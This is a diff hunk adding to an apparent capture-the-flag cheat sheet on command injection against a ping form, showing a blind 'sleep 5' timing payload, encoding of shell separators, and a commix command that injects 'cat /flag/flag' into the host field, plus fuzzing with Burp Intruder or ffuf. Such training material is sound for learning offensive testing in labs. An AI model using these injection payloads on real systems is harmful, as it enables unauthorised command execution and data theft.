@@ -19,6 +19,13 @@ curl -s -d 'host=127.0.0.1;sleep 5' $T/ping -w '%{time_total}\n'   # blind: timi
 Forms send `+` as space; with `curl -d` encode `;`=`%3b`, `&`=`%26`, `|`=`%7c`, newline=`%0a`
 or use `--data-urlencode`.
 
+**Standard tool**: commix tries every separator for you and runs your command:
+```bash
+commix -u "$T/ping" --data "host=127.0.0.1" -p host --batch --os-cmd "cat /flag/flag"
+```
+Burp Intruder / ffuf with `wordlists/fuzz/cmdi-quick.txt` on the field also shows which separator
+works. More: [tools/commix.md](../tools/commix.md).
+
 ## 2. Separators & substitution (bash/sh)
 
 | Syntax | Runs second command… |
